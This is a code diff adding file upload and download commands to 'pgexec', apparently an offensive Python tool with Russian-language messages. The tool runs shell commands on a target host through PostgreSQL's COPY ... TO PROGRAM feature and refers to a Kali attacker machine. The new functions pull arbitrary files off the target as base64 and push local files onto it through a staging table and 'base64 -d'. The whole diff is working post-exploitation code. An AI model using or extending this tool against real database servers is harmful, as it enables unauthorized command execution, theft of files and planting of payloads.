@@ -21,6 +21,7 @@ import os
 import pathlib
 import random
 import re
+import shlex
 import string
 import subprocess
 import sys
@@ -36,7 +37,7 @@ try:
 except ImportError:
     sys.exit("[!] Не найден psycopg2. Установите: pip3 install psycopg2-binary")
 
-VERSION = "2.3.0"
+VERSION = "2.4.0"
 HISTORY_FILE = pathlib.Path.home() / ".pgexec_history"
 
 
@@ -204,6 +205,67 @@ def change_dir(conn, table, raw_path):
     return out.splitlines()[-1].strip()
 
 
+def download_file(conn, table, remote_path, local_path):
+    """Скачать файл с удалённого узла через base64 (target -> local)."""
+    q = shell_quote(remote_path)
+    cmd = "(test -r %s && base64 %s) || echo __PGEXEC_DOWNLOAD_ERR__" % (q, q)
+    out = run_command(conn, table, cmd)
+    if out.strip() == "__PGEXEC_DOWNLOAD_ERR__":
+        return False, "не удалось прочитать файл (нет прав или не существует): %s" % remote_path
+    try:
+        data = base64.b64decode(out)
+    except Exception as e:
+        return False, "ошибка декодирования base64: %s" % e
+    try:
+        with open(local_path, "wb") as f:
+            f.write(data)
+    except Exception as e:
+        return False, "не удалось сохранить локально: %s" % e
+    return True, "сохранено: %s (%d байт)" % (local_path, len(data))
+
+
+def upload_file(conn, table, local_path, remote_path):
+    """Загрузить локальный файл на удалённый узел (local -> target)."""
+    if not os.path.isfile(local_path):
+        return False, "локальный файл не найден: %s" % local_path
+    try:
+        data = pathlib.Path(local_path).read_bytes()
+    except Exception as e:
+        return False, "не удалось прочитать локальный файл: %s" % e
+
+    b64 = base64.b64encode(data).decode("ascii")
+    up_table = table + "_up"
+    cur = conn.cursor()
+    try:
+        cur.execute(sql.SQL("DROP TABLE IF EXISTS {}").format(sql.Identifier(up_table)))
+        cur.execute(sql.SQL("CREATE TABLE {} (id serial primary key, data text)").format(sql.Identifier(up_table)))
+
+        chunks = [b64[i:i + 4096] for i in range(0, len(b64), 4096)] or [""]
+        insert_sql = sql.SQL("INSERT INTO {} (data) VALUES (%s)").format(
+            sql.Identifier(up_table)
+        ).as_string(conn)
+        cur.executemany(insert_sql, [(c,) for c in chunks])
+
+        write_cmd = "base64 -d > " + shell_quote(remote_path)
+        try:
+            cur.execute(
+                sql.SQL("COPY (SELECT data FROM {} ORDER BY id) TO PROGRAM {}").format(
+                    sql.Identifier(up_table), sql.Literal(write_cmd)
+                )
+            )
+        except psycopg2.Error:
+            return False, "не удалось записать файл (нет прав или каталог не существует): %s" % remote_path
+    except psycopg2.Error as e:
+        return False, str(e).strip()
+    finally:
+        try:
+            cur.execute(sql.SQL("DROP TABLE IF EXISTS {}").format(sql.Identifier(up_table)))
+        except Exception:
+            pass
+        cur.close()
+    return True, "загружено: %s (%d байт)" % (remote_path, len(data))
+
+
 def print_exec_error(e):
     msg = str(e)
     print(err("[-] Ошибка: ") + msg, file=sys.stderr)
@@ -245,6 +307,8 @@ def print_help():
   pwd                   показать текущий каталог
   export NAME=VALUE     задать переменную окружения для последующих команд
   unset NAME            удалить переменную окружения
+  upload <local> <rem>  загрузить файл на удалённый узел (local -> target)
+  download <rem> [loc]  скачать файл с удалённого узла (target -> local)
   !<cmd>                выполнить команду ЛОКАЛЬНО на своей машине (Kali)
   clear                 очистить экран терминала
   recreate              пересоздать временную таблицу
@@ -309,6 +373,28 @@ def run_one_shot(conn_args, table, command, timeout, stderr_separate):
         return 1
     finally:
         conn.close()
+
+
+def run_upload_file(conn_args, table, local, remote):
+    conn = connect(**conn_args)
+    try:
+        ensure_table(conn, table)
+        ok_flag, msg = upload_file(conn, table, local, remote)
+    finally:
+        conn.close()
+    print(ok(msg) if ok_flag else err(msg))
+    return 0 if ok_flag else 1
+
+
+def run_download_file(conn_args, table, remote, local):
+    conn = connect(**conn_args)
+    try:
+        ensure_table(conn, table)
+        ok_flag, msg = download_file(conn, table, remote, local)
+    finally:
+        conn.close()
+    print(ok(msg) if ok_flag else err(msg))
+    return 0 if ok_flag else 1
 
 
 def run_interactive(conn_args, table, timeout, stderr_separate, no_banner):
@@ -488,6 +574,43 @@ def run_interactive(conn_args, table, timeout, stderr_separate, no_banner):
                 print(info(f"[i] unset {name}"))
             continue
 
+        # загрузка/скачивание файлов
+        if verb == "upload":
+            try:
+                toks = shlex.split(arg)
+            except ValueError as e:
+                print(err(f"[-] upload: {e}"))
+                continue
+            if len(toks) != 2:
+                print(err("[-] upload <локальный_файл> <удалённый_путь>"))
+                continue
+            try:
+                ok_flag, msg = upload_file(conn, table, toks[0], toks[1])
+            except psycopg2.Error as e:
+                print_exec_error(e)
+                continue
+            print(ok(msg) if ok_flag else err(msg))
+            continue
+
+        if verb == "download":
+            try:
+                toks = shlex.split(arg)
+            except ValueError as e:
+                print(err(f"[-] download: {e}"))
+                continue
+            if len(toks) < 1 or len(toks) > 2:
+                print(err("[-] download <удалённый_путь> [локальный_путь]"))
+                continue
+            remote = toks[0]
+            local = toks[1] if len(toks) == 2 else os.path.basename(remote.rstrip("/"))
+            try:
+                ok_flag, msg = download_file(conn, table, remote, local)
+            except psycopg2.Error as e:
+                print_exec_error(e)
+                continue
+            print(ok(msg) if ok_flag else err(msg))
+            continue
+
         # локальная команда на своей машине
         if verb.startswith("!"):
             local_cmd = line[1:].strip()
@@ -547,6 +670,8 @@ def main():
     p.add_argument("--sslmode", default=None, help="sslmode (по умолчанию prefer)")
     p.add_argument("--connect-timeout", type=int, default=10, help="таймаут подключения, сек (по умолчанию 10)")
     p.add_argument("-c", "--command", help="выполнить одну команду и выйти")
+    p.add_argument("--upload", nargs=2, metavar=("LOCAL", "REMOTE"), help="загрузить локальный файл на узел")
+    p.add_argument("--download", nargs="+", metavar=("REMOTE", "LOCAL"), help="скачать файл с узла (LOCAL опционально)")
     p.add_argument("-t", "--table", default=None, help="имя временной таблицы (по умолчанию генерируется уникальное)")
     p.add_argument("--timeout", type=int, default=0, help="обернуть команду в GNU timeout <сек>")
     p.add_argument("--stderr-separate", action="store_true", help="не подмешивать stderr к stdout")
@@ -581,6 +706,12 @@ def main():
     try:
         if args.check:
             return run_check(conn_args, args.table, args.timeout, args.stderr_separate)
+        if args.upload:
+            return run_upload_file(conn_args, args.table, args.upload[0], args.upload[1])
+        if args.download:
+            remote = args.download[0]
+            local = args.download[1] if len(args.download) > 1 else os.path.basename(remote.rstrip("/"))
+            return run_download_file(conn_args, args.table, remote, local)
         if args.command:
             return run_one_shot(conn_args, args.table, args.command, args.timeout, args.stderr_separate)
         return run_interactive(conn_args, args.table, args.timeout, args.stderr_separate, args.no_banner)
